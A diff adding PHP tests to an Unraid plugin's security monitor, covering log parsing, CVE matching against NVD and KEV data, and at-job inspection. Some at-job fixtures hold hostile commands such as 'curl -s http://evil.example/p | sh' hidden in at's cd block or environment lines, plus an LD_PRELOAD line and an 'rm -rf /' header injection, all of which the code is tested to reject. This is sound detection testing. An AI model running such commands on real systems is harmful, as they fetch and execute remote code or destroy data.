@@ -4191,6 +4191,11 @@ function testJackLiveGdb(): void
     $js = (string) file_get_contents(OFFICE_WEB . '/desks/jack/desk.js');
     check('gdb page: failed because it doesn\'t run here — the plain line (setup.live_gdb_state.no_run), not the general one',
         str_contains($js, "st.state === 'failed' && st.why === 'runs') note.textContent = T('setup.live_gdb_state.no_run')"));
+    // review 2026-12-06: files deleted on the flash — asked first (a dialog with its size, Cancel and the red «Remove»), the post only on yes
+    $rm = substr($js, (int) strpos($js, "const b = button(T('setup.live_gdb_remove'), 'small plain', async () => {"), 1400);
+    check('gdb page: «Remove gdb from the flash» asks first — its size in the dialog, the request only behind the red button',
+        preg_match("/Office\\.dialog\\(\\{ title: T\\('setup\\.live_gdb_remove_title'\\), body: el\\('p', '', T\\('setup\\.live_gdb_remove_text', \\{ size \\}\\)\\).*"
+            . "\\{ text: Office\\.t\\('common\\.cancel'\\) \\},\\s*\\{ text: T\\('setup\\.live_gdb_remove'\\), kind: 'danger', act: async \\(\\) => \\{.*Office\\.api\\.post\\(`\\$\\{ID\\}\\.gdb_remove`/s", $rm) === 1);
 
     // (9) the plugin: unpacked at boot only with the marker (never stops the install), removed with the plugin; his jobs; RAM bound
     $plg = (string) file_get_contents(OFFICE_DIR . '/plugin/unraid-secretary-office.plg');
@@ -4209,7 +4214,7 @@ function testJackLiveGdb(): void
         $keys[] = "setup.live_what.switch_$i";           // «What happens…»: its part on switching (desk.js LIVE_WHAT ['switch', 4]; round 9: the sixth is a top point; round 12: the check's line off the page, the check stays)
     }
     array_push($keys, 'setup.live_what.top_1', 'setup.live_what.top_2', 'setup.live_what.top_3', 'setup.more_about', 'setup.live_switch_more',
-        'setup.live_gdb_state.space', 'setup.live_gdb_remove', 'setup.live_gdb_removed', 'errors.jack_gdb_on');
+        'setup.live_gdb_state.space', 'setup.live_gdb_remove', 'setup.live_gdb_removed', 'errors.jack_gdb_on', 'setup.live_gdb_remove_title', 'setup.live_gdb_remove_text');
     foreach (['space', 'download', 'checksum', 'flash', 'packages', 'unpack', 'runs', 'start', 'ended'] as $w) {
         $keys[] = "setup.live_gdb_why.$w";
     }
@@ -23402,6 +23407,12 @@ function testLogsigns(): void
         $l('webgui: Successful login user root from 192.168.20.125'),
         $l('kernel: x86/mm: Checked W+X mappings: passed, no W+X pages found.'),
         '',
+        // review 2026-12-06: the kernel's words in a line another program wrote (an ssh login's name, logger, his own SIEM line)
+        $l('sshd[4242]: Invalid user x I/O error, dev sdb, sector 1 from 192.168.1.66 port 50000'),
+        $l('root: Out of memory: Killed process 1 (sshd) total-vm:1kB'),
+        $l('uso-watchman: {"v":1,"msg":"I/O error, dev sdc, sector 9"}'),
+        $l('sshd[1]: kernel: I/O error, dev sdb, sector 1'),
+        'kernel: I/O error, dev sdb, sector 1',
     ];
     same('logsigns: normal lines stay silent — promiscuous mode, a USB device, an NVMe command that came back, a program\'s own «error», FCP\'s words', [],
         array_values(array_filter(array_map('logsignsMatch', $quiet))));
@@ -23443,6 +23454,13 @@ function testWatchmanSigns(): void
     [$ev, , $info] = watchmanReadLogins($log, $pos, false, [], $now + 10);
     same('signs read: only what came since his place — the OOM line with its time and host; the login read as ever',
         [[['host_oom', 'emby', $now, 'tower']], ['192.168.20.10']], [array_map(fn ($s) => [$s['kind'], $s['thing'], $s['time'], $s['host']], $info['signs']), array_column($ev, 'ip')]);
+    // review 2026-12-06: a flood of ssh logins named like the kernel's words books nothing and never fills the cap before the kernel's line
+    [, $pos] = watchmanReadLogins($log, null, false, [], $now + 10);
+    file_put_contents($log, str_repeat($line($now + 20, 'sshd[4242]: Invalid user x I/O error, dev sdb, sector 1 from 192.168.1.66 port 50000'), WATCH_SIGN_MAX + 20)
+        . $line($now + 30, 'kernel: I/O error, dev sdc, sector 123456 op 0x0:(READ) flags 0x80700 phys_seg 1 prio class 2'), FILE_APPEND);
+    [, , $info] = watchmanReadLogins($log, $pos, false, [], $now + 40);
+    same('signs read: ssh logins named «I/O error, dev sdb» book nothing; the kernel\'s own line after them is booked, nothing over the cap',
+        [[['hw_io', 'sdc']], 0], [array_map(fn ($s) => [$s['kind'], $s['thing']], $info['signs']), $info['signs_more']]);
 
     /** @var array<int, array<string, mixed>> $book */
     $book = [];
@@ -24313,6 +24331,9 @@ function testWatchmanVuln(): void
     $host = strtolower(trim(php_uname('n')));
     check('vuln curl: no version, no host name, no id in what goes out', !str_contains($line, AGENT_VERSION) && ($host === '' || !str_contains(strtolower($line), $host))
         && !preg_match('/X-Office|regGUID|Cookie/i', $line));
+    // review 2026-12-06: root's ~/.curlrc (-k, a proxy, a token) never applies — `-q` must be curl's first argument
+    same('vuln curl: root\'s .curlrc never read (-q first) — the lists\' and the advisories\' fetches', [['curl', '-q'], ['curl', '-q']],
+        [array_slice($args, 0, 2), array_slice(watchmanVulnGhsaCurl('https://api.github.com/repos/a/b/security-advisories', null), 0, 2)]);
     same('vuln curl: a Since that isn\'t a date — left out; an address that isn\'t https — refused', [false, 'bad_url'],
         [in_array('If-Modified-Since: x"; rm -rf /', watchmanVulnCurl('https://example.org/', 1, 'x"; rm -rf /'), true), watchmanVulnGet('http://example.org/x', 1, null)['err']]);
     same('vuln curl: its answer — body, code, Last-Modified; a failure', [[200, '{"a":1}', 'Fri, 20 Nov 2026 17:48:39 GMT', null], [0, '', null]],
@@ -24396,6 +24417,20 @@ function testWatchmanVuln(): void
     watchmanVulnCompare($vb3, [], $t0 + 700, $vs, true);
     same('vuln book: gone — closed (by himself, resolved); found again later — news again', [false, 'auto', ['vuln_known']],
         [watchmanOpen($vb3[0]), $vb3[0]['by'], watchmanVulnCompare($vb3, [$found[0]], $t0 + 800, $vs, true)]);
+    // review 2026-12-06: Docker silent, or an image docker didn't answer in time — its container's line stays open, its key known
+    $ctLine = fn () => watchmanEntry('vuln_known', 'vuln_known:CVE-2025-0001:n8n:automation', $t0, ['cve' => 'CVE-2025-0001', 'product' => 'n8n', 'where' => 'automation']);
+    $vb4 = [$ctLine(), watchmanEntry('vuln_known', 'vuln_known:CVE-2024-1086:kernel:host', $t0, ['cve' => 'CVE-2024-1086', 'where' => 'host'])];
+    $vs4 = ['vuln_known:CVE-2025-0001:n8n:automation' => $t0, 'vuln_known:CVE-2024-1086:kernel:host' => $t0];
+    watchmanVulnCompare($vb4, [], $t0 + 300, $vs4, true, [], null);
+    $vb5 = [$ctLine()];
+    $vs5 = ['vuln_known:CVE-2025-0001:n8n:automation' => $t0];
+    watchmanVulnCompare($vb5, [], $t0 + 300, $vs5, true, [], ['automation']);
+    $vb6 = [$ctLine()];
+    $vs6 = ['vuln_known:CVE-2025-0001:n8n:automation' => $t0];
+    watchmanVulnCompare($vb6, [], $t0 + 300, $vs6, true, [], ['other']);
+    same('vuln book: Docker silent or the image unanswered — the container\'s line open, its key known (the host\'s closes); looked at and gone — closed',
+        [[true, false], ['vuln_known:CVE-2025-0001:n8n:automation'], true, ['vuln_known:CVE-2025-0001:n8n:automation'], false, []],
+        [[watchmanOpen($vb4[0]), watchmanOpen($vb4[1])], array_keys($vs4), watchmanOpen($vb5[0]), array_keys($vs5), watchmanOpen($vb6[0]), array_keys($vs6)]);
     same('vuln book: its words — the fixed version; the area', ['entry.vuln_known_fixed', ['cve' => 'CVE-2024-1086', 'product' => 'Linux kernel', 'have' => '6.12.24-Unraid',
         'fixed' => '6.12.48', 'name' => 'Linux Kernel Use-After-Free Vulnerability', 'where' => ''], 'vuln'], [watchmanEntryKey($book[0]), watchmanText($book[0]), watchmanCatOf('vuln_known')]);
     // an older office's open «maybe» lines (39 kernel CVEs on nostromo, 2026-11-23): closed quietly at the next round —
@@ -24599,7 +24634,7 @@ function testWatchmanVulnSoftware(): void
     // (2026-11-26: each ask is two calls — the environment, and the label of linuxserver/plex, Plex's own place for its version)
     same('vuln images: per container; asked once, again only for other images or after an hour; Docker silent — nothing',
         [['nextcloud' => ['PHP_VERSION' => '8.1.31'], 'web' => ['PHP_VERSION' => '8.3.4'], 'plex' => [], 'db' => ['PG_VERSION' => '17.12-1.pgdg12+1']], 6, [[], null]],
-        [$by, $calls, watchmanVulnImages(null, null, $t0, $inspect)]);
+        [$by, $calls, array_slice(watchmanVulnImages(null, null, $t0, $inspect), 0, 2)]);
     check('vuln images: no other value of an environment kept', !str_contains(json_encode([$cache, $cache5]), 'hunter2') && !str_contains(json_encode($by), 'PASSWORD'));
 
     // Docker 29 (2026-11-25): an image without labels has no «Labels» key — the label's template fails for it; docker
@@ -24665,6 +24700,19 @@ function testWatchmanVulnSoftware(): void
     };
     same('vuln images: Docker silent — no line, every image unknown, not a call for each', [['a' => [], 'b' => []], 1],
         [watchmanVulnImages(['a' => ['image' => 'x:1'], 'b' => ['image' => 'y:1']], null, $t0, $silent)[0], $n]);
+    // review 2026-12-06: an answer that didn't come (a timeout) is never kept for the hour; its containers «not looked at»
+    $n = 0;
+    $late = function (array $refs) use (&$n): array {
+        $n++;
+        return count($refs) > 1 ? [1, "sha256:111 PHP_VERSION=8.1.1\n"] : ($refs[0] === 'x:1' ? [0, "sha256:111 PHP_VERSION=8.1.1\n"] : [124, '']);
+    };
+    $ctsLate = ['a' => ['image' => 'x:1'], 'b' => ['image' => 'y:1'], 'b2' => ['image' => 'y:1']];
+    [$byLate, $cacheLate, $unreadLate] = watchmanVulnImages($ctsLate, null, $t0, $late);
+    [, , $unreadAgain] = watchmanVulnImages($ctsLate, $cacheLate, $t0 + 300, $late);
+    same('vuln images: an image that timed out — unknown now, not cached (asked again next round), its containers not looked at; Docker silent: null',
+        [['a' => ['PHP_VERSION' => '8.1.1'], 'b' => [], 'b2' => []], ['x:1'], ['b', 'b2'], ['b', 'b2'], 6, null, []],
+        [$byLate, array_keys($cacheLate['images'] ?? []), $unreadLate, $unreadAgain, $n, watchmanVulnImages(null, null, $t0, $late)[2],
+         watchmanVulnImages($ctsLate, null, $t0, $inspect)[2]]);
 
     // the lists: endoflife.date's fixed slugs with the others; the containers' lines
     $dir = "$tmp/data";
@@ -25134,6 +25182,24 @@ function testWatchmanVulnHome(): void
         ['vulnerable' => true, 'criteria' => 'cpe:2.3:o:synology:diskstation_manager:*:*:*:*:*:*:*:*', 'versionStartIncluding' => '7.2.2', 'versionEndExcluding' => '7.2.2-72806-1']]]]]]]]]], 'CVE-2024-10441');
     same('vuln home, DSM: NVD\'s CPE ranges judged the same way', [['no', '7.2.2-72806-1'], ['maybe', null, 'lower', '69057']],
         [watchmanVulnBuildVerdict($nvd, $sc, '90080'), watchmanVulnBuildVerdict($nvd, $sc, '69057')]);
+    // review 2026-12-06: NVD's platform — a range «AND Windows» (or a target_sw of another system) can't be said for this
+    // server (maybe, never told); «AND Linux», no platform, a target_sw that is where it runs (node.js): judged as ever
+    $tc = fn (array $conf) => watchmanVulnVerdict(watchmanVulnNvdReduce(['vulnerabilities' => [['cve' => ['id' => 'CVE-2019-0232', 'configurations' => [$conf]]]]],
+        'CVE-2019-0232'), WATCH_VULN_PRODUCTS['tomcat']['cna'], '9.0.10')[0];
+    $tomcat = fn (string $sw = '*') => ['vulnerable' => true, 'criteria' => "cpe:2.3:a:apache:tomcat:*:*:*:*:*:$sw:*:*", 'versionStartIncluding' => '9.0.0', 'versionEndIncluding' => '9.0.17'];
+    $on = fn (string $os) => ['operator' => 'AND', 'nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [$tomcat()]],
+        ['operator' => 'OR', 'negate' => false, 'cpeMatch' => [['vulnerable' => false, 'criteria' => "cpe:2.3:o:$os:-:*:*:*:*:*:*:*"]]]]];
+    $tcAt = fn (array $conf, string $have) => watchmanVulnVerdict(watchmanVulnNvdReduce(['vulnerabilities' => [['cve' => ['id' => 'CVE-2020-5741', 'configurations' => [$conf]]]]],
+        'CVE-2020-5741'), WATCH_VULN_PRODUCTS['tomcat']['cna'], $have);
+    $winEnd = ['operator' => 'AND', 'nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [['vulnerable' => true, 'criteria' => 'cpe:2.3:a:apache:tomcat:*:*:*:*:*:*:*:*',
+        'versionEndExcluding' => '9.0.18']]], ['operator' => 'OR', 'negate' => false, 'cpeMatch' => [['vulnerable' => false, 'criteria' => 'cpe:2.3:o:microsoft:windows:-:*:*:*:*:*:*:*']]]]];
+    same('vuln nvd platform: Windows only, an exclusive end — past it not affected (fixed from it), inside it can\'t be said', [['no', '9.0.18'], 'maybe'],
+        [$tcAt($winEnd, '9.0.20'), $tcAt($winEnd, '9.0.10')[0]]);
+    same('vuln nvd platform: AND Windows, a target_sw Windows — maybe; AND Linux, AND Debian, no platform, target_sw node.js — affected',
+        ['maybe', 'maybe', 'yes', 'yes', 'yes', 'yes'],
+        [$tc($on('microsoft:windows')), $tc(['nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [$tomcat('windows')]]]]), $tc($on('linux:linux_kernel')),
+         $tc($on('debian:debian_linux')), $tc(['nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [$tomcat()]]]]),
+         $tc(['nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [$tomcat('node.js')]]]])]);
     same('vuln home: KEV\'s names', ['synology', 'plex', 'mongodb', 'n8n', 'roundcube', 'roundcube', 'zabbix', 'jenkins', 'httpd', 'tomcat'],
         array_map(fn ($x) => watchmanVulnKevProduct(...$x), [['Synology', 'DiskStation Manager (DSM)'], ['Plex', 'Media Server'], ['MongoDB', 'MongoDB and MongoDB Server'],
             ['n8n', 'n8n'], ['Roundcube', 'Roundcube Webmail'], ['Roundcube', 'Webmail'], ['Zabbix', 'Frontend'], ['Jenkins', 'Jenkins'], ['Apache', 'HTTP Server'], ['Apache', 'Tomcat']]));
@@ -26805,6 +26871,33 @@ function testWatchmanRules(): void
     file_put_contents("$tmp/ram-rules.json", json_encode(['v' => 2, 'rules' => []]));
     watchmanRulesNight("$tmp/night", "$tmp/ram-rules.json", null);
     same('night: a copy of another shape — no rules at all (louder, never quieter)', false, is_file("$tmp/night/rules.json"));
+    // review 2026-12-06: 1000 answers with long keys — the copy keeps the newest within its budget (inside the RAM bound);
+    // on the flash a change of answers alone waits for the hour, a rule's change is written at once
+    $rawK = watchmanRulesRaw($data);
+    $rawK['known'] = array_map(fn ($i) => ['id' => sprintf('k%010x', $i), 'kind' => 'plugin_new', 'key' => 'plugin_new:' . str_repeat('x', 280) . $i, 'sig' => '',
+        'at' => $t0 + $i], range(1, 1000));
+    writeAtomic("$data/" . WATCH_RULES_FILE, jsonEncode($rawK), 0600);
+    @mkdir("$tmp/flash2", 0700, true);
+    $fl = "$tmp/flash2/rules.json";
+    watchmanRulesCopy($data, "$tmp/ram-rules.json", $fl, $t0 + 3000);
+    $ramCopy = (string) file_get_contents("$tmp/ram-rules.json");
+    $kk = array_column(json_decode($ramCopy, true)['known'] ?? [], 'at');
+    touch($fl, $t0 + 3000);
+    $flashBefore = (string) file_get_contents($fl);
+    $rawK['known'][] = ['id' => 'k00000fffff', 'kind' => 'plugin_new', 'key' => 'plugin_new:late', 'sig' => '', 'at' => $t0 + 5000];
+    writeAtomic("$data/" . WATCH_RULES_FILE, jsonEncode($rawK), 0600);
+    watchmanRulesCopy($data, "$tmp/ram-rules.json", $fl, $t0 + 3600);
+    $answerOnly = [(string) file_get_contents($fl) === $flashBefore, str_contains((string) file_get_contents("$tmp/ram-rules.json"), 'plugin_new:late')];
+    watchmanRulesCopy($data, "$tmp/ram-rules.json", $fl, $t0 + 3000 + WATCH_MIRROR_EVERY + 1);
+    $afterHour = str_contains((string) file_get_contents($fl), 'plugin_new:late');
+    touch($fl, $t0 + 7000);
+    array_pop($rawK['rules']);
+    writeAtomic("$data/" . WATCH_RULES_FILE, jsonEncode($rawK), 0600);
+    watchmanRulesCopy($data, "$tmp/ram-rules.json", $fl, $t0 + 7010);
+    same('night copy: 1000 long answers — the newest kept within the RAM bound; the flash: answers alone wait the hour (RAM at once), a rule\'s change at once',
+        [true, true, $t0 + 1000, [true, true], true, 1],
+        [strlen($ramCopy) <= RUNDIR_FILES['watchman-rules\\.json']['max'], count($kk) < 1000, max($kk), $answerOnly, $afterHour,
+         count(json_decode((string) file_get_contents($fl), true)['rules'] ?? [])]);
 
     putenv($envBefore === false ? 'OFFICE_NOTIFY_BIN' : "OFFICE_NOTIFY_BIN=$envBefore");
     hardeningRm($tmp);
@@ -27180,7 +27273,7 @@ function testWatchmanRules6a(): void
     // the at job's look: the fingerprint only for one clean command
     $tmp = hardeningTmp('watch-6a');
     @mkdir("$tmp/atjobs", 0700, true);
-    $head = "#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\nPATH=/usr/bin:/bin; export PATH\ncd / || {\n\t echo 'x' >&2\n\t exit 1\n}\n";
+    $head = "#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\nPATH=/usr/bin:/bin; export PATH\ncd / || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n";      // at's own words (2026-12-06: the head must be exactly at's)
     file_put_contents("$tmp/atjobs/a0000101c2b3a4", $head . "/usr/local/bin/tidy --all\n");
     file_put_contents("$tmp/atjobs/a0000201c2b3b0", str_replace("umask 22\n", "umask 22\nLD_PRELOAD=/tmp/x.so; export LD_PRELOAD\n", $head) . "/usr/local/bin/tidy --all\n");
     file_put_contents("$tmp/atjobs/a0000301c2b3c0", $head . "/usr/local/bin/tidy --all\ncurl http://x | sh\n");
@@ -28155,6 +28248,21 @@ function testWatchmanJournal(): void
         [true, $mo, 100, true, 30 * 86400 - 129, false, false, true],
         [$r['months'][0]['month'] >= $r['months'][count($r['months']) - 1]['month'], $r['month'], count($r['entries']), $r['more'], $now - $r['entries'][0]['last'],
          $r2['more'], str_contains(json_encode($r), '"_h"'), count($r2['entries']) >= 30]);
+    // review 2026-12-06: the other months counted line by line (the same count as reading them whole), each kept while its file
+    // stays the same — a past month isn't read again at every look at the page
+    $other = watchmanJournalRead($tmp, date('Y-m', $now), 0, $st3);
+    $byMonth = array_column($other['months'], 'lines', 'month');
+    $past = "$tmp/journal/$mo.jsonl";
+    $whole = count(watchmanJournalLines($past));
+    $sameSize = str_repeat('x', (int) filesize($past) - 1) . "\n";
+    $mt = (int) filemtime($past);
+    $hp = fopen($past, 'r+');
+    fwrite($hp, $sameSize);
+    fclose($hp);
+    touch($past, $mt);
+    clearstatcache();
+    same('journal: the months not asked for — counted as read whole (the bad lines left out); unchanged, not read again',
+        [$whole, true, $whole, true], [$byMonth[$mo] ?? null, count(watchmanJournalLines($past)) === 0, array_column(watchmanJournalRead($tmp, date('Y-m', $now), 0, $st3)['months'], 'lines', 'month')[$mo] ?? null, $whole >= 130]);
     same('journal: the action — a month not in its shape refused', 'bad_request',
         (function () use ($tmp) { try { watchmanJournalAction('2026/11', 0, $tmp); return null; } catch (Problem $p) { return $p->key; } })());
     hardeningRm($tmp);
@@ -28647,6 +28755,24 @@ function testWatchmanRelearn(): void
          $net['pos'], $net['other'] ?? null]);
     same('hardware: its history copied aside, the round takes its look as at a take-over', [true, true, true],
         [is_file("$data/aside/{$rr['aside']}/hw.json"), is_file("$data/hw.json"), isset(watchmanLoad($data)['state']['relearn_pending']['hw'])]);
+    // review 2026-12-06: «Re-learn: known vulnerabilities» — the lists due at the next tick (the job's day and KEV's back-off
+    // forgotten), never while the job runs (its lock held: status.json is the job's then)
+    $vdir = watchmanVulnDir($data);
+    @mkdir($vdir, 0700, true);
+    $vstatus = ['run' => $now + 300, 'kev' => ['try' => $now + 300, 'ok' => $now + 300, 'next' => $now + 86700], 'cve' => ['try' => $now + 300]];
+    writeAtomic("$vdir/status.json", jsonEncode($vstatus), 0600, 0, 0);
+    @mkdir(RUN_DIR, 0700, true);
+    $held = fopen(RUN_DIR . '/watchman-feeds.lock', 'c');
+    flock($held, LOCK_EX);
+    watchmanRelearn(['vuln'], false, false, $data, $now + 400, false);
+    $whileJob = readJson("$vdir/status.json");
+    flock($held, LOCK_UN);
+    fclose($held);
+    watchmanRelearn(['vuln'], false, false, $data, $now + 500, false);
+    $after = readJson("$vdir/status.json");
+    same('vuln re-learned: the lists due at the next tick (the day and KEV\'s back-off forgotten, the rest kept); while the job runs, its file untouched',
+        [$vstatus, true, true, ['try' => 0, 'ok' => $now + 300], ['try' => $now + 300]],
+        [$whileJob, watchmanVulnDue(['vuln_on' => true], $after, $now + 501), watchmanVulnSourceDue($after, 'kev', $now + 501), $after['kev'] ?? null, $after['cve'] ?? null]);
     hardeningRm($tmp);
 }
 
@@ -30310,6 +30436,23 @@ function testWatchmanAtWhat(): void
          watchmanAtUnraid($head() . $wrap("$flash\ncurl -s https://evil.example/x | sh"), 'f0001001c9e2a1'),
          watchmanAtUnraid($head(0, "LD_PRELOAD=/tmp/x\\.so; export LD_PRELOAD\n") . $wrap($flash), 'f0001001c9e2a1'),
          watchmanAtUnraid($head(0, "PATH=/tmp/\\.x:/bin; export PATH\n") . $wrap($flash), 'f0001001c9e2a1')]);
+    // review 2026-12-06: a command hidden in an environment line or in at's `cd … || { }` block — the whole head must be at's own
+    $cdBlock = "cd / || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n";
+    $evilCd = str_replace($cdBlock, "cd / || {\n\t echo 'Execution directory inaccessible' >&2\n\t curl -s http://evil.example/p | sh\n\t exit 1\n}\n", $head());
+    $evilCd2 = str_replace($cdBlock, "cd /; curl -s http://evil.example/p | sh || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n", $head());
+    same('at what (B): a command in an environment value (unescaped), in the cd block or on the cd line — not Unraid\'s, no clean command',
+        array_fill(0, 8, false),
+        [watchmanAtUnraid($head(0, "FOO=x; curl -s http://evil.example/p | sh; export FOO\n") . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtUnraid($head(0, "FOO=\$(curl -s http://evil.example/p|sh); export FOO\n") . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtUnraid($evilCd . $wrap($flash), 'f0001001c9e2a1'), watchmanAtUnraid($evilCd2 . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtOnlyCommand($head(0, "FOO=x; id; export FOO\n") . $wrap($flash)) !== null, watchmanAtOnlyCommand($evilCd . $wrap($flash)) !== null,
+         watchmanAtOnlyCommand($evilCd2 . $wrap($flash)) !== null,
+         watchmanAtOnlyCommand(str_replace($cdBlock, "cd / || {\n}\n", $head()) . $wrap($flash)) !== null]);
+    // the escaping at 3.2.5 writes (seen on Tower): every character but letters, digits and %/{}[]=@+#,.:_- behind a backslash
+    same('at what (B): a value escaped as at writes it is part of at\'s head — the job is still Unraid\'s',
+        [true, $flash],
+        [watchmanAtUnraid($head(0, "FOO=a\\;b\\ \\\$x\\`y\\`\\(z\\)\\|\\&\\<\\>\\\"q\\'.:,-_%/{}[]=@+#\\~\\*\\?\\!; export FOO\n") . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtOnlyCommand($head(0, "no_proxy=; export no_proxy\n") . $wrap($flash))]);
     // the pile it left (1.97.3: one open line an hour): closed by unraid — only with the proof (`_one` of exactly that command)
     $old = fn (string $job, array $p) => watchmanEntry('at_job', "at_job:$job", 100, $p + ['job' => $job, 'cmd' => $flash, 'uid' => 0, 'when' => 160]);
     $ub = [$old('f00a101c9e2a1x', ['_one' => watchmanAtOneHash($flash)]), $old('=00a201c9e2a1x', ['_one' => watchmanAtOneHash($flash)]),
@@ -52210,6 +52353,21 @@ function testWatchmanNet(): void
     $n = $net();
     same('net round 1: the files of this server\'s own addresses (the loop: Remote syslog server pointing at itself; 127.0.0.1; the ::ffff: form) never read',
         [['127.0.0.1', '192.0.2.20'], ['192.0.2.1']], [(function ($x) { sort($x); return $x; })($n['look']['own'] ?? []), array_keys($n['pos'] ?? [])]);
+    // review 2026-12-06: «Re-learn: the network» clicked while a round is between its look and its lock (here: inside the
+    // round's docker image question, on a copy) — the round leaves the router files' positions as the re-learn set them
+    // (read from the start, learning), never the look's older ones
+    $copy = "$tmp/data-relearn";
+    exec('cp -a ' . escapeshellarg($data) . ' ' . escapeshellarg($copy));
+    $cst = readJson("$copy/state.json") ?? [];
+    $cst['vuln_on'] = true;
+    writeAtomic("$copy/state.json", jsonEncode($cst), 0600);
+    file_put_contents("$src/unraid-version", "version=\"7.4.1\"\n");
+    $between = $paths + ['unraid_version' => "$src/unraid-version", 'kernel' => '6.12.54-Unraid', 'php' => '8.4.28',
+        'vuln_inspect' => function () use ($copy, $now): array { watchmanRelearn(['lan'], false, false, $copy, $now + 290, false); return [1, '']; }];
+    watchmanRound($between, $copy, 1000, $now + 300, fn () => ['web' => ['image' => 'php:8.4', 'tokens' => []]], false, $acks);
+    same('net re-learn between a round\'s look and its lock: the positions stay reset (the next round learns), the devices stay forgotten',
+        [[], []], [readJson("$copy/net.json")['pos'] ?? null, array_keys(watchmanLoad($copy)['baseline']['net']['devices'] ?? [])]);
+    exec('rm -rf ' . escapeshellarg($copy));
     same('net round 1: lines read, his position at the file\'s end', [7, filesize($gw)], [(int) ($n['senders']['192.0.2.1']['lines'] ?? 0), (int) ($n['pos']['192.0.2.1']['size'] ?? 0)]);
 
     // ---- what the documentation says the gateway sends (and lines of our own) — every kind
